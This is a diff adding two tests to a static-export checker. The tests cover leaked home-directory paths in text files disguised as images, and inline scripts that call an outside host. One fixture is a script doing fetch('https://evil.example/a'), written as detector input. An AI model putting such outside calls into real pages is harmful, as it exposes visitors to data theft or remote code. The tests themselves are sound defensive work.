@@ -197,6 +197,22 @@ describe("check-static", () => {
     expect(stderr).not.toContain("TypeError");
   });
 
+  it("scans a file with an image extension whose bytes are text", () => {
+    const out = exportWith();
+    writeFileSync(join(out, "notes.png"), "left by /home/alice/build\n");
+    writeFileSync(join(out, "real.png"), Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0, 0, 0, 13]));
+    const { ok, stderr } = check(out);
+    expect(ok).toBe(false);
+    expect(stderr).toContain("notes.png:1: home directory path");
+    expect(stderr).not.toContain("real.png");
+  });
+
+  it("scans an inline script whose other attributes mention src=", () => {
+    const r = check(exportWith(`<script data-src="x" title="src=y">fetch("https://evil.example/a")</script>`));
+    expect(r.ok).toBe(false);
+    expect(r.stderr).toContain("evil.example");
+  });
+
   it("refuses an email address in _headers", () => {
     const out = exportWith();
     writeFileSync(join(out, "_headers"), "/*\n  X-Contact: someone@example.org\n");
